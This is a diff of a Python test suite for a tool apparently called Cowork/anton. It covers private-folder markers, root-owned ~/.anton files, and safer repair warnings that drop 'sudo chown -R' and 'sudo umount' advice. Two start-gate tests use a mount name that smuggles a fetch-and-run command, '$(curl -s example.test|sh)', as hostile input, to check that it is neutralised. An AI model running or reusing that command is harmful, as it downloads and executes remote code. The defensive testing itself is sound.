@@ -1478,6 +1478,10 @@ def test_a_marker_at_its_second_name_counts(project, monkeypatch):
     [
         "a-renamed-group-writable-file",
         "a-file-without-the-body",
+        "numeric-time",
+        "timestamp-without-milliseconds",
+        "unknown-key",
+        "oversized-marker",
         "a-file-with-a-second-name",
         "a-folder",
         "a-file-another-account-owns",
@@ -1498,6 +1502,14 @@ def test_a_marker_that_is_not_the_users_own_never_skips_the_walk(project, monkey
         _write_marker(marker, mode=0o664)
     elif case == "a-file-without-the-body":
         _write_marker(marker, body="a log line\n")
+    elif case == "numeric-time":
+        _write_marker(marker, body='{"tightenedAt":123}')
+    elif case == "timestamp-without-milliseconds":
+        _write_marker(marker, body='{"tightenedAt":"2026-11-27T12:00:00Z"}')
+    elif case == "unknown-key":
+        _write_marker(marker, body='{"tightenedAt":"2026-11-27T12:00:00.000Z","other":true}')
+    elif case == "oversized-marker":
+        _write_marker(marker, body=" " * 256 + _ANTON_MARKER_BODY.decode())
     elif case == "a-file-with-a-second-name":
         _write_marker(marker)
         os.link(marker, project.parent / "elsewhere")
@@ -1537,8 +1549,30 @@ def test_a_use_that_closes_anton_again_walks_again_whatever_its_marker_says(proj
     _plant(anton, entry)
     report_entries_as_another_accounts(monkeypatch, "planted.md")
 
-    with pytest.raises(PrivateFolderRefused, match=rf"^\.anton/{re.escape(entry)} in the project belongs to another account"):
-        _protect(project, memory=True)
+    _write_marker(anton / private_project._TREE_MARKERS[1])
+    for _ in range(2):
+        with pytest.raises(PrivateFolderRefused, match=rf"^\.anton/{re.escape(entry)} in the project belongs to another account"):
+            _protect(project, memory=True)
+        assert not _markers(anton)
+
+
+@posix_only
+def test_failed_marker_removal_leaves_a_reopened_tree_unfinished(project, monkeypatch):
+    _protect(project)
+    anton = project / ".anton"
+    anton.chmod(0o755)
+
+    def refuse_remove(*_args):
+        raise OSError(errno.EIO, "unable to remove old marker")
+
+    with monkeypatch.context() as failed:
+        failed.setattr(private_project, "dir_unlink", refuse_remove)
+        with pytest.raises(PrivateFolderRefused):
+            _protect(project)
+    assert stat.S_IMODE(anton.stat().st_mode) == 0o755
+    _protect(project)
+    assert stat.S_IMODE(anton.stat().st_mode) == 0o700
+    assert _markers(anton) == [private_project.PRIVATE_TREE_MARKER]
 
 
 @posix_only
@@ -1952,7 +1986,7 @@ def test_a_file_another_account_owns_two_levels_down_is_refused_on_windows(proje
         ("windows-10-1607-to-1803", {"posix"}, 87, True),
         # A build that ignores the unknown flag finds the file read-only.
         ("windows-10-1607-to-1803-ignoring-the-flag", {"posix"}, 5, True),
-        ("a-share-or-an-older-windows", set(), 87, False),
+        ("a-share-or-an-older-windows", set(), 87, True),
     ],
 )
 def test_a_read_only_two_name_file_two_levels_down_is_cut_on_windows(
@@ -1981,6 +2015,13 @@ def test_a_read_only_two_name_file_two_levels_down_is_cut_on_windows(
 
     monkeypatch.setattr(private_project, "_rename_by_handle", rename)
     try:
+        if not renames_taken:
+            with pytest.raises(PrivateFolderRefused):
+                _protect(project)
+            assert os.path.samefile(pack, twin)
+            assert os.lstat(twin).st_file_attributes & stat.FILE_ATTRIBUTE_READONLY
+            assert not _markers(anton)
+            return
         _protect(project)
 
         assert not os.path.samefile(pack, twin)
@@ -3110,8 +3151,9 @@ def test_a_skill_root_owns_is_left_out_with_a_warning_that_says_why(tmp_path, mo
     said = {
         "a-skill-folder-sudo-left": (
             "root_owned",
-            f"root, or an account that can act as root, owns {shown(entry)}, as a run with sudo can leave it. If it "
-            'is in a folder of yours, make it yours with sudo chown -R "$USER" on it',
+            f"root, or an account that can act as root, owns {shown(entry)}, as a run with sudo can leave it. "
+            "Ask an administrator to verify this entry and all its names before repairing it. "
+            "For an unsafe link, have them remove only the link and leave its target unchanged",
         ),
         "a-library-skill-its-group-can-write": (
             "roots_writable",
@@ -3176,10 +3218,11 @@ def test_each_reason_a_turns_copy_leaves_a_skill_out_has_its_own_warning():
     assert set(harness._SKILL_LEFT_OUT) == set(SkillCopySkip) - {SkillCopySkip.EXCLUDED}
     for template in harness._SKILL_LEFT_OUT.values():
         assert template.count("%s") == 2
-    # A skill that loses an entry root left, or a link, tells the user what to
-    # do, never to ask an administrator.
+    root_message = harness._SKILL_LEFT_OUT[SkillCopySkip.ROOT_OWNED]
+    assert "verify this entry and all its names" in root_message
+    assert "leave its target unchanged" in root_message
+    assert "chown" not in root_message
     for reason in (
-        SkillCopySkip.ROOT_OWNED,
         SkillCopySkip.ROOTS_WRITABLE,
         SkillCopySkip.ROOTS_UNREADABLE,
         SkillCopySkip.LINK_TARGET_NOT_THE_USERS,
@@ -3204,33 +3247,23 @@ def test_each_way_a_file_in_the_anton_home_is_left_out_has_its_own_warning_and_r
             settings._DATASOURCES_FILE_LEFT_OUT[found],
             refusal,
         ):
-            # The command keeps its trailing slash, which follows a ~/.anton that is a link.
-            assert (private_project.ROOTS_ANTON_HOME_FIX in message) is roots
-            assert ("Remove it" in message) is (
-                found in (private_project.UsersFile.NOT_THE_USERS, private_project.UsersFile.ADMINISTRATORS)
-            )
+            assert "chown" not in message
+            assert "with sudo if" not in message
+            if roots or found is private_project.UsersFile.ADMINISTRATORS:
+                assert "Ask an administrator to verify the folder, this entry and all its names" in message
+                assert "repair only the affected entry" in message
+                assert "remove just the link and leave its target unchanged" in message
+            assert ("Remove it" in message) is (found is private_project.UsersFile.NOT_THE_USERS)
             # Root and an administrator are named as such, never as another account.
             assert ("another account owns it" in message or "belongs to another account" in message) is (
                 found is private_project.UsersFile.NOT_THE_USERS
             )
             # chown would change an entry with another name at every name.
             assert ("Don't change its owner" in message) is (found is private_project.UsersFile.OTHER_NAME)
-            # chown -R changes root's link, not a file outside ~/.anton that
-            # it leads to, so each warning that gives the command for a file
-            # root left says what to do with such a link.
-            assert ("delete the link instead" in message) is (
-                found
-                in (
-                    private_project.UsersFile.ROOTS_UNREADABLE,
-                    private_project.UsersFile.ROOTS_WRITABLE,
-                    private_project.UsersFile.ROOTS_ANTON_HOME,
-                )
-            )
-            # The user can't delete an entry from a folder root owns, such as
-            # a ~/.anton a run of sudo anton made, so the advice says so.
-            assert message.count("delete the link instead") == message.count(
-                "delete the link instead, with sudo if root owns the folder that holds it"
-            )
+            if found is private_project.UsersFile.OTHER_NAME:
+                assert "verify all its names and remove only this name if it is unsafe" in message
+            if found is private_project.UsersFile.ROOTS_WRITABLE:
+                assert "Verify its contents before use" in message
             # A ~/.anton the user can't search shows nothing of the name, so
             # the warning names the folder root owns, not the name's owner.
             assert "root owns it" not in message and "belongs to root," not in message
@@ -4926,7 +4959,7 @@ def test_a_desktop_put_beside_a_planted_entry_answers_409_naming_it(desktop_proj
     assert not (anton / "anton.md").exists()
 
 
-# ── chmod errors on the desktop's private writes (R4) ───────────────────────
+# ── chmod errors on the desktop's private writes ───────────────────────
 
 
 @posix_only
@@ -5181,6 +5214,10 @@ def _fresh_python(
     child_env["PYTHONPATH"] = os.pathsep.join(
         filter(None, [str(packages) if packages else None, str(checkout), os.environ.get("PYTHONPATH")])
     )
+    # These cases reproduce an installed server. A source checkout now
+    # defaults to the isolated development home (covered in test_cowork_home).
+    if packages is None and script != _IMPORT_THE_SERVER_WITHOUT_GRP_OR_PWD:
+        script = "from cowork.common import paths\npaths._running_from_source = lambda: False\n" + script
     if script_file is not None:
         script_file.write_text(script, encoding="utf-8")
         command = [sys.executable, str(script_file), *args]
@@ -5231,6 +5268,7 @@ def legacy_home(tmp_path, monkeypatch):
     home = tmp_path / "home"
     (home / ".anton").mkdir(parents=True)
     monkeypatch.setenv("HOME", str(home))
+    monkeypatch.setattr(paths, "_running_from_source", lambda: False)
     monkeypatch.setattr(paths, "_DEFAULT_HOME", home / ".cowork")
     monkeypatch.delenv("COWORK_HOME", raising=False)
     monkeypatch.delenv("COWORK_TENANCY_MODE", raising=False)
@@ -6078,8 +6116,8 @@ def test_a_desktop_settings_chain_keeps_a_legacy_env_root_made_that_the_user_can
 def test_a_desktop_settings_chain_leaves_out_a_legacy_env_root_made_that_the_user_cant_read(
     legacy_home, monkeypatch, caplog, mode, group
 ):
-    # Only that file is left out, never ~/.anton, and the warning gives the
-    # command that makes it the user's. In the user's own group, the group's
+    # Only that file is left out. Its warning asks for verification of the
+    # exact entry. In the user's own group, the group's
     # bits decide, whatever the others' bits say. Where the bits let the
     # user read and the kernel doesn't, as an access list or a group the
     # process doesn't hold can make it, the kernel decides: here the file is
@@ -6096,7 +6134,7 @@ def test_a_desktop_settings_chain_leaves_out_a_legacy_env_root_made_that_the_use
     [(reason, shown, message)] = _settings_left_out(caplog)
     assert (reason, shown) == ("roots_unreadable", "~/.anton/.env")
     assert "root or an administrator left it, as running anton with sudo can, and it is no file you can read" in message
-    assert 'run sudo chown -R "$USER" ~/.anton/, and restart Cowork' in message
+    assert message.endswith(f"{private_project.ROOTS_ANTON_HOME_FIX} Restart Cowork")
 
 
 @posix_only
@@ -6163,7 +6201,7 @@ def test_a_desktop_settings_chain_leaves_out_a_legacy_env_root_made_that_its_gro
 ):
     # sudo makes files 0644 or 0600. Another account may have written a file
     # of root's that its group or others can write, so it never counts as the
-    # user's, and the warning gives the command that makes it the user's.
+    # user's, and the warning asks for its contents to be verified.
     from cowork.common.settings.app_settings import _env_file_chain
 
     legacy = legacy_home / ".anton" / ".env"
@@ -6184,10 +6222,8 @@ def test_a_desktop_settings_chain_leaves_out_a_legacy_env_root_made_that_its_gro
     assert (reason, shown) == (left_out, "~/.anton/.env")
     assert message == (
         "Left ~/.anton/.env out of the settings: root or an administrator left it, as running anton with sudo can, "
-        "and its group or others can write it or the file it leads to. Another account may have written it, so "
-        "check what it holds before you make it yours: Cowork reads it once it is. To make it yours, run "
-        'sudo chown -R "$USER" ~/.anton/, and restart Cowork. If it is a link to a file outside ~/.anton, that '
-        "command changes only the link, so delete the link instead, with sudo if root owns the folder that holds it"
+        "and its group or others can write it or the file it leads to. Another account may have written it. "
+        f"Verify its contents before use. {private_project.ROOTS_ANTON_HOME_FIX} Restart Cowork"
     )
 
 
@@ -6305,8 +6341,7 @@ def test_a_desktop_settings_chain_judges_a_link_root_made_in_the_anton_home_by_w
     if left_out == "roots_link_refused":
         assert message == (
             "Left ~/.anton/.env out of the settings: root or an administrator made it, and another account owns or "
-            'can change what it leads to. Run sudo chown -R "$USER" ~/.anton/ to make it yours, then delete it, and '
-            "restart Cowork"
+            f"can change what it leads to. {private_project.ROOTS_ANTON_HOME_FIX} Restart Cowork"
         )
     elif left_out == "unchecked":
         assert message == (
@@ -6314,16 +6349,8 @@ def test_a_desktop_settings_chain_judges_a_link_root_made_in_the_anton_home_by_w
             "what it leads to. Restart Cowork to try again"
         )
     else:
-        # chown -R changes root's link, not a file outside ~/.anton that it
-        # leads to, so the warning says to delete such a link instead.
-        assert 'run sudo chown -R "$USER" ~/.anton/, and restart Cowork. If it is a link to ' in message
-        assert message.endswith(
-            private_project.ROOTS_LINK_OUTSIDE_FIX
-            if left_out == "roots_writable"
-            else private_project.ROOTS_LINK_ELSEWHERE_FIX
-        )
-        # The user can't delete an entry from a folder root owns.
-        assert message.endswith("so delete the link instead, with sudo if root owns the folder that holds it")
+        assert message.endswith(f"{private_project.ROOTS_ANTON_HOME_FIX} Restart Cowork")
+        assert "leave its target unchanged" in message
     assert "Remove it" not in message
 
 
@@ -6382,7 +6409,7 @@ def test_a_desktop_settings_chain_passes_over_a_link_root_made_that_leads_to_no_
 ):
     # Root's link to its own folder, or to a device, holds nothing that could
     # be another account's, and it is no settings file either: it is passed
-    # over alone with the command, never refused with "Remove it".
+    # over with advice to verify the entry and leave the target unchanged.
     from cowork.common.settings.app_settings import _env_file_chain
 
     legacy_home.chmod(0o755)
@@ -6405,9 +6432,7 @@ def test_a_desktop_settings_chain_passes_over_a_link_root_made_that_leads_to_no_
     assert (reason, shown) == ("roots_unreadable", "~/.anton/.env")
     assert message == (
         "Left ~/.anton/.env out of the settings: root or an administrator left it, as running anton with sudo can, "
-        'and it is no file you can read. To make it yours, run sudo chown -R "$USER" ~/.anton/, and restart Cowork. '
-        "If it is a link to nothing, to a folder, or to a file outside ~/.anton that isn't yours, Cowork won't read "
-        "it after that command either, so delete the link instead, with sudo if root owns the folder that holds it"
+        f"and it is no file you can read. {private_project.ROOTS_ANTON_HOME_FIX} Restart Cowork"
     )
 
 
@@ -6481,8 +6506,8 @@ def test_a_desktop_settings_chain_leaves_out_an_env_root_owns_that_root_alone_ca
 
 _ROOTS_ANTON_HOME_LEFT_OUT = (
     "Left ~/.anton/.env out of the settings: root owns the ~/.anton that holds it, as running anton with sudo before "
-    "~/.anton existed can leave it, and Cowork takes root's entries only in a ~/.anton you own. To make ~/.anton "
-    'and what it holds yours, run sudo chown -R "$USER" ~/.anton/, and restart Cowork'
+    "~/.anton existed can leave it, and Cowork takes root's entries only in a ~/.anton you own. "
+    f"{private_project.ROOTS_ANTON_HOME_FIX} Restart Cowork"
 )
 
 
@@ -6499,22 +6524,12 @@ _IN_AN_ANTON_HOME_ROOT_OWNS = {
 
 @posix_only
 @pytest.mark.parametrize("case", list(_IN_AN_ANTON_HOME_ROOT_OWNS))
-def test_a_desktop_settings_chain_gives_the_chown_command_for_roots_env_in_an_anton_home_root_owns(
+def test_a_desktop_settings_chain_requests_targeted_repair_for_roots_env_in_an_anton_home_root_owns(
     legacy_home, monkeypatch, caplog, case
 ):
-    # A run of sudo anton before ~/.anton existed leaves ~/.anton itself to
-    # root, since macOS's sudo keeps HOME. The user can't remove an entry from
-    # root's folder, so the warning gives the command that makes ~/.anton and
-    # what it holds the user's, as anton's start gives it for root's
-    # ~/.anton, and never says to remove the file. Before, the warning said
-    # "Remove it, or make it yours" and named no command. Root's link there
-    # is judged by where it leads, as in a ~/.anton the user owns: after the
-    # command, root's link to root's file its group or others can write in
-    # ~/.anton is the user's own link to the user's own file, which the
-    # settings read, so the warning asks the user to check that file first.
-    # No entry of root's counts there, so a link whose resolution fails for
-    # an error that stays, such as a name longer than the system allows, gets
-    # the command too, never only "Restart Cowork to try again".
+    # A root-owned home can prevent the user from inspecting any entry.
+    # A shared writable file still needs its contents checked, and a link
+    # to another account's file calls for repair of the link alone.
     from cowork.common.settings.app_settings import _env_file_chain
 
     legacy = legacy_home / ".anton" / ".env"
@@ -6551,18 +6566,15 @@ def test_a_desktop_settings_chain_gives_the_chown_command_for_roots_env_in_an_an
     assert shown == "~/.anton/.env"
     assert reason == _IN_AN_ANTON_HOME_ROOT_OWNS[case]
     if reason == "roots_writable":
-        # Another account may have written it, so the warning asks the user
-        # to check it before the command makes it theirs, and it names root,
-        # never another account, as its owner.
-        assert "check what it holds before you make it yours" in message
+        assert "Verify its contents before use" in message
         assert "another account" not in message.split(". ")[0]
     elif reason == "roots_link_refused":
-        # The user can delete the link once the command makes it theirs.
-        assert "then delete it" in message
+        assert "remove just the link and leave its target unchanged" in message
     else:
         assert message.startswith(_ROOTS_ANTON_HOME_LEFT_OUT)
         assert "another account" not in message.split(". ")[0]
-    assert 'sudo chown -R "$USER" ~/.anton/' in message
+    assert "verify the folder, this entry and all its names" in message
+    assert "chown" not in message
     assert "Remove it" not in message
 
 
@@ -6570,11 +6582,8 @@ def test_a_desktop_settings_chain_gives_the_chown_command_for_roots_env_in_an_an
 def test_a_desktop_settings_chain_names_an_administrators_env_in_an_anton_home_root_owns_as_an_administrators(
     legacy_home, monkeypatch, caplog
 ):
-    # Only root's own entries in a ~/.anton root owns get the command that
-    # makes ~/.anton the user's, as anton gives it only for uid 0. An
-    # administrator's file there is named as an administrator's, and since
-    # root owns the folder that holds it, its warning says to remove it with
-    # sudo.
+    # An administrator's file is identified separately from a root-owned
+    # file, and both instructions limit repair to the verified entry.
     from cowork.common.settings.app_settings import _env_file_chain
 
     legacy = legacy_home / ".anton" / ".env"
@@ -6589,18 +6598,16 @@ def test_a_desktop_settings_chain_names_an_administrators_env_in_an_anton_home_r
     [(reason, shown, message)] = _settings_left_out(caplog)
     assert (reason, shown) == ("administrators", "~/.anton/.env")
     assert "root or an administrator owns it" in message
-    assert "Remove it, with sudo if root owns the folder that holds it, or make it yours" in message
+    assert "repair only the affected entry" in message
     assert "sudo chown" not in message
 
 
 @posix_only
 @pytest.mark.usefixtures("desktop")
-def test_a_desktop_server_gives_the_chown_command_for_roots_datasources_file_in_an_anton_home_root_owns(
+def test_a_desktop_server_requests_targeted_repair_for_roots_datasources_in_an_anton_home_root_owns(
     home_with_anton, monkeypatch, caplog
 ):
-    # Root's datasources.md in a ~/.anton root owns is left out, and the
-    # warning and a connect's refusal give the command that makes ~/.anton
-    # and what it holds the user's, never "Remove it".
+    # A warning and a connect refusal both give the same targeted advice.
     from anton.core.datasources.datasource_registry import DatasourceRegistry
 
     from cowork.harnesses.anton_harness.settings import (
@@ -6623,14 +6630,14 @@ def test_a_desktop_server_gives_the_chown_command_for_roots_datasources_file_in_
     assert left_out.getMessage().startswith(
         "Left anton's datasources.md out of the data sources: root owns the ~/.anton that holds it, as running "
         "anton with sudo before ~/.anton existed can leave it, and Cowork takes root's entries only in a ~/.anton "
-        'you own. To make ~/.anton and what it holds yours, run sudo chown -R "$USER" ~/.anton/, and restart Cowork'
+        f"you own. {private_project.ROOTS_ANTON_HOME_FIX} Restart Cowork"
     )
     refusal = refuse_rewriting_another_accounts_datasources("acme-warehouse")
     assert refusal is not None
     assert refusal.startswith(
         "~/.anton/datasources.md is in a ~/.anton that root owns, as running anton with sudo before ~/.anton "
-        "existed can leave it, so Cowork won't add the acme-warehouse engine to it. To make ~/.anton and what it "
-        'holds yours, run sudo chown -R "$USER" ~/.anton/, and try again.'
+        "existed can leave it, so Cowork won't add the acme-warehouse engine to it. "
+        f"{private_project.ROOTS_ANTON_HOME_FIX} Try again."
     )
     for text in (left_out.getMessage(), refusal):
         assert "Remove it" not in text
@@ -6675,16 +6682,16 @@ print(json.dumps(seen))
 
 @posix_only
 @pytest.mark.skipif(hasattr(os, "geteuid") and os.geteuid() == 0, reason="root searches any folder")
-def test_a_desktop_servers_settings_and_data_sources_give_the_chown_command_in_an_anton_home_root_owns_that_the_user_cant_search(
+def test_settings_and_data_sources_request_targeted_repair_when_the_user_cant_search_roots_anton_home(
     tmp_path,
 ):
     # anton makes ~/.anton 0700, so after a run of sudo anton before
     # ~/.anton existed the user can't even look a name up in it. Before, the
     # chain took ~/.anton/.env for a missing file and kept it, and the first
     # settings object raised PermissionError while cowork.db.session
-    # imported, and no message gave the command that makes ~/.anton the
-    # user's. Now the server's settings and anton's data sources leave both
-    # files out with that command, and every settings object builds. The
+    # imported. Now the server's settings and anton's data sources leave
+    # both files out and name the folder for an administrator to check.
+    # Every settings object builds. The
     # desktop start still stops later, at anton's own settings import
     # (test_a_desktop_start_still_stops_at_antons_settings_import_in_an_anton_home_root_owns_that_the_user_cant_search).
     home = tmp_path / "home"
@@ -6710,7 +6717,8 @@ def test_a_desktop_servers_settings_and_data_sources_give_the_chown_command_in_a
         "Left anton's datasources.md out of the data sources: root owns the ~/.anton that holds it"
     ) == 1
     for text in (done.stderr, seen["refusal"]):
-        assert 'sudo chown -R "$USER" ~/.anton/' in text
+        assert "verify the folder, this entry and all its names" in text
+        assert "chown" not in text
         assert "Remove it" not in text
         assert "PermissionError" not in text
 
@@ -6754,7 +6762,7 @@ def test_a_desktop_start_still_stops_at_antons_settings_import_in_an_anton_home_
     tmp_path,
 ):
     # A limit the PR names: the server's own settings leave ~/.anton/.env out
-    # with the chown command first, but the anton release uv.lock pins builds
+    # with repair advice first, but the anton release uv.lock pins builds
     # its .env chain when anton.config.settings imports, and its by-name
     # is_file() of ~/.anton/.env raises PermissionError in such a ~/.anton.
     # The desktop start's first call into anton imports it, so the start
@@ -6774,7 +6782,7 @@ def test_a_desktop_start_still_stops_at_antons_settings_import_in_an_anton_home_
     assert done.returncode == 0, done.stderr
     seen = json.loads(done.stdout.splitlines()[-1])
     assert seen == {"raised": "PermissionError", "in": ["<module>", "_build_env_files"]}
-    # The server's warning, with the command, comes first.
+    # The server's warning with targeted repair advice comes first.
     assert done.stderr.count(_ROOTS_ANTON_HOME_LEFT_OUT) == 1
     assert done.stderr.index(_ROOTS_ANTON_HOME_LEFT_OUT) < done.stderr.index("the start asks anton")
 
@@ -6786,7 +6794,7 @@ def test_a_desktop_settings_chain_leaves_out_an_env_in_an_anton_home_the_user_ca
     legacy_home, monkeypatch, caplog, owner
 ):
     # A name in a folder the user can't search is no missing file: the chain
-    # leaves it out with a warning, the chown command in root's ~/.anton.
+    # leaves it out with repair advice for a root-owned folder.
     from cowork.common.settings.app_settings import _env_file_chain
 
     anton_home = legacy_home / ".anton"
@@ -6943,8 +6951,8 @@ def test_a_desktop_registry_names_a_datasources_file_in_an_anton_home_root_owns_
     # anton asks is_file before each read. Path.is_file raised PermissionError
     # in a ~/.anton the user can't search, and the checked read took the name
     # for a missing file, so a ~/.anton that root came to own after the start
-    # read as no engines without a word. Now the read names it, with the
-    # command that makes ~/.anton the user's.
+    # read as no engines without a word. Now the read names the folder
+    # and tells the user to have the affected entry checked.
     from anton.core.datasources.datasource_registry import DatasourceRegistry
 
     from cowork.harnesses.anton_harness import settings
@@ -6968,7 +6976,7 @@ def test_a_desktop_registry_names_a_datasources_file_in_an_anton_home_root_owns_
     assert all("run_the_users_check" not in snippet for snippet in snippets)
     left_out = [record for record in caplog.records if getattr(record, "event", None) == "datasources_file_left_out"]
     assert [record.reason for record in left_out] == ["roots_anton_home"]
-    assert 'sudo chown -R "$USER" ~/.anton/' in left_out[0].getMessage()
+    assert "verify the folder, this entry and all its names" in left_out[0].getMessage()
 
 
 @posix_only
@@ -7404,8 +7412,7 @@ def test_a_desktop_server_takes_a_datasources_file_root_made_in_the_anton_home_a
 ):
     # sudo anton leaves ~/.anton/datasources.md to root. A file the user can
     # read is kept, as anton keeps it. One the user can't read is left out on
-    # its own, and the warning and a connect's refusal give the command that
-    # makes it the user's.
+    # its own. The warning and refusal give targeted repair advice.
     from anton.core.datasources.datasource_registry import DatasourceRegistry
 
     from cowork.harnesses.anton_harness.settings import refuse_rewriting_another_accounts_datasources
@@ -7438,29 +7445,22 @@ def test_a_desktop_server_takes_a_datasources_file_root_made_in_the_anton_home_a
         assert left_out[0].getMessage() == (
             "Left anton's datasources.md out of the data sources: root or an administrator left it, as running anton "
             "with sudo can, and its group or others can write it or the file it leads to. Another account may have "
-            "written it, so check what it holds before you make it yours: Cowork reads it once it is. To make it "
-            'yours, run sudo chown -R "$USER" ~/.anton/, and restart Cowork. If it is a link to a file outside '
-            "~/.anton, that command changes only the link, so delete the link instead, with sudo if root owns the "
-            "folder that holds it"
+            f"written it. Verify its contents before use. {private_project.ROOTS_ANTON_HOME_FIX} Restart Cowork"
         )
         assert refusal == (
             "~/.anton/datasources.md is an entry root or an administrator left, as running anton with sudo can, and "
             "its group or others can write it or the file it leads to, so Cowork won't add the acme-warehouse "
-            "engine to it. Another account may have written it, so check what it holds before you make it yours: "
-            'Cowork reads it once it is. To make it yours, run sudo chown -R "$USER" ~/.anton/, and try again. If '
-            "it is a link to a file outside ~/.anton, that command changes only the link, so delete the link "
-            "instead, with sudo if root owns the folder that holds it, and try again."
+            "engine to it. Another account may have written it. Verify its contents before use. "
+            f"{private_project.ROOTS_ANTON_HOME_FIX} Try again."
         )
     else:
         assert "run_the_users_check" not in DatasourceRegistry().get("postgres").test_snippet
         assert [record.reason for record in left_out] == ["roots_unreadable"]
-        assert 'run sudo chown -R "$USER" ~/.anton/, and restart Cowork' in left_out[0].getMessage()
+        assert left_out[0].getMessage().endswith(f"{private_project.ROOTS_ANTON_HOME_FIX} Restart Cowork")
         assert refusal == (
             "~/.anton/datasources.md is an entry root or an administrator left, as running anton with sudo can, and "
-            "it is no file you can read, so Cowork won't add the acme-warehouse engine to it. To make it yours, run "
-            'sudo chown -R "$USER" ~/.anton/, and try again. If it is a link to nothing, to a folder, or to a file '
-            "outside ~/.anton that isn't yours, Cowork won't read it after that command either, so delete the link "
-            "instead, with sudo if root owns the folder that holds it, and try again."
+            "it is no file you can read, so Cowork won't add the acme-warehouse engine to it. "
+            f"{private_project.ROOTS_ANTON_HOME_FIX} Try again."
         )
     assert engines.read_text(encoding="utf-8") == _ROOTS_ENGINE
 
@@ -7859,7 +7859,7 @@ def test_a_desktop_settings_check_names_a_mount_at_the_name_whose_program_refuse
     # kernel's mount ID: the file is left out as on another account's
     # mount, with the warning to have it unmounted. Before, it was left out
     # as in a folder the user can't open, which the user can, or, in a
-    # ~/.anton root owns, with the chown command.
+    # ~/.anton root owns, with advice for repairing the entry.
     legacy = legacy_home / ".anton" / ".env"
     _write_private(legacy, "COWORK_PROJECTS_DIR=/somewhere/projects\n")
     legacy.parent.chmod(0o755)
@@ -7908,7 +7908,7 @@ def test_a_desktop_settings_check_leaves_a_name_it_may_not_name_to_the_rest_of_t
     # lists another account's FUSE mount elsewhere. When the open that only
     # names it is refused too, as a folder on the way the user may not
     # search refuses it, the rest of the check names the file: in a
-    # ~/.anton root owns with the chown command, and in one the user owns
+    # ~/.anton root owns with targeted repair advice, and in one the user owns
     # as in a folder the user can't search. Any other error from that open,
     # such as EIO, leaves the file out as one whose mount couldn't be
     # checked.
@@ -8670,10 +8670,10 @@ def _remove_the_auth_token(home: Path, monkeypatch, caplog) -> str | None:
     env.chmod(0o600)
     real_read = auth_middleware.read_settings_text
 
-    def read_before_the_mount(path: Path) -> str | None:
+    def read_before_the_mount(path: Path, **kwargs) -> str | None:
         with monkeypatch.context() as before:
             before.setattr(private_project, "_read_mount_table", lambda: "")
-            return real_read(path)
+            return real_read(path, **kwargs)
 
     monkeypatch.setattr(auth_middleware, "read_settings_text", read_before_the_mount)
     return None if auth_middleware.remove_auth_token(env) else _settings_not_written(caplog)
@@ -9016,6 +9016,7 @@ def start_gate_desktop(tmp_path, monkeypatch) -> _DataFolders:
     for folder in folders:
         folder.mkdir(parents=True, mode=0o700)
     monkeypatch.setenv("HOME", str(user))
+    monkeypatch.setattr(paths, "_running_from_source", lambda: False)
     monkeypatch.setattr(paths, "_DEFAULT_HOME", folders.cowork_home)
     monkeypatch.delenv("COWORK_HOME", raising=False)
     monkeypatch.setenv("COWORK_PRIVATE_PROJECT_DIRS", "true")
@@ -9321,10 +9322,8 @@ def test_the_start_gates_refusal_keeps_a_mount_name_another_account_chose_to_one
 ):
     # Another account that can write a data folder names the mount it makes
     # there. The refusal shows that name in its one line, with a character
-    # that isn't printable, such as a newline, as "?", and gives it to
-    # umount as one word, so pasting the command runs nothing the name
-    # holds. Before, the name went into the command as it was, and a newline
-    # in it split the line the desktop shows.
+    # that isn't printable, such as a newline, as "?". Never suggest a
+    # command on that changed path, which might name a different mount.
     home = start_gate_desktop.cowork_home
     top = home / "x$(curl -s example.test|sh)\n;y"
 
@@ -9334,7 +9333,7 @@ def test_the_start_gates_refusal_keeps_a_mount_name_another_account_chose_to_one
     shown = f"{home}/x$(curl -s example.test|sh)?;y"
     assert refused.value.code == (
         f"cowork-server: Cowork won't start, because another account's FUSE mount at {shown} sits at, above or "
-        f"inside ~/.cowork, which Cowork keeps private to you. Unmount it (sudo umount '{shown}'), or ask an "
+        f"inside ~/.cowork, which Cowork keeps private to you. Unmount it, or ask an "
         "administrator to, then start Cowork again"
     )
 
@@ -9363,7 +9362,7 @@ def test_the_start_gate_refuses_another_accounts_fuse_mount_whose_top_holds_a_li
     shown = f"{home}/x?y"
     assert refused.value.code == (
         f"cowork-server: Cowork won't start, because another account's FUSE mount at {shown} sits at, above or "
-        f"inside ~/.cowork, which Cowork keeps private to you. Unmount it (sudo umount '{shown}'), or ask an "
+        f"inside ~/.cowork, which Cowork keeps private to you. Unmount it, or ask an "
         "administrator to, then start Cowork again"
     )
 
@@ -9838,7 +9837,7 @@ def _refused_by_the_listing(top: Path, folder: Path, *, missing: Path | None = N
     if missing is None:
         return words
     return (
-        f"{words}. If {missing} isn't there yet, make it (mkdir {shlex.quote(str(missing))}) and start Cowork again "
+        f"{words}. If {missing} isn't there yet, make it (mkdir -m 700 {shlex.quote(str(missing))}) and start Cowork again "
         "instead"
     )
 
@@ -10186,8 +10185,9 @@ def test_the_listing_refusal_says_to_make_the_scratch_links_target_a_reboot_remo
     assert refused.value.reason == "others_fuse"
     assert refused.value.code == _refused_by_the_listing(top, scratch, missing=target)
     command = refused.value.code.rsplit("(", 1)[1].split(")", 1)[0]
-    assert shlex.split(command) == ["mkdir", str(target)]
+    assert shlex.split(command) == ["mkdir", "-m", "700", str(target)]
     subprocess.run(shlex.split(command), check=True)
+    assert stat.S_IMODE(target.stat().st_mode) == 0o700
 
     _start_with_the_mount_table(monkeypatch, *lines)
 
@@ -11376,6 +11376,7 @@ sys.addaudithook(audit)
 def directory(module):
     return module.AccountDirectory(user="me", members={}, administrators=frozenset({"root"}), administrator_uids=frozenset({0}))
 PUT_IN = {
+    "cowork.common.paths": lambda module: setattr(module, "_running_from_source", lambda: False),
     "cowork.common.private_project": lambda module: (
         setattr(module, "_mount_table_text", lambda: table),
         setattr(module, "_mount_id", lambda fd: None if fd is None else root_mount_id),
@@ -11519,7 +11520,7 @@ def test_a_desktop_server_leaves_out_a_datasources_link_root_made_that_it_cant_t
 ):
     # sudo anton can leave ~/.anton/datasources.md as a link of root's. One
     # that leads to another account's file is left out, and the warning and a
-    # connect's refusal say to run the command and then delete it. One whose
+    # connect's refusal limit repair to the unsafe link. One whose
     # resolution fails for another reason asks to try again.
     from anton.core.datasources.datasource_registry import DatasourceRegistry
 
@@ -11565,13 +11566,12 @@ def test_a_desktop_server_leaves_out_a_datasources_link_root_made_that_it_cant_t
         assert [record.reason for record in left_out] == ["roots_link_refused"]
         assert left_out[0].getMessage() == (
             "Left anton's datasources.md out of the data sources: root or an administrator made it, and another "
